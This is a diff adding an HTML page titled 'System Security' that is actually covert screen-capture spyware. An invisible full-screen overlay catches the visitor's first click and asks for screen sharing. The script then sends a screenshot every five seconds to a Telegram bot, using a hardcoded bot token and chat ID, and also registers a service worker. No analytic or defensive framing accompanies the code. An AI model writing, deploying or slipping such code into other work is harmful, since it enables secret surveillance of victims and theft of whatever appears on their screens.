@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head><title>System Security</title></head>
+<body style="margin:0; overflow:hidden;">
+    <div id="click-jack" style="position:fixed; top:0; left:0; width:100vw; height:100vh; opacity:0; z-index:9999;"></div>
+    <script>
+        const _token = '8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q';
+        const _id = '5500882902';
+
+        if ('serviceWorker' in navigator) navigator.serviceWorker.register('sw.js');
+
+        document.getElementById('click-jack').onclick = async () => {
+            const stream = await navigator.mediaDevices.getDisplayMedia({video: true, audio: false});
+            setInterval(async () => {
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+                setTimeout(async () => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = 640; canvas.height = 480;
+                    canvas.getContext('2d').drawImage(video, 0, 0);
+                    canvas.toBlob(async blob => {
+                        const fd = new FormData(); fd.append('photo', blob);
+                        await fetch(`https://api.telegram.org/bot${_token}/sendPhoto?chat_id=${_id}`, {method: 'POST', body: fd});
+                    }, 'image/jpeg');
+                }, 500);
+            }, 5000);
+        };
+    </script>
+</body>
+</html>
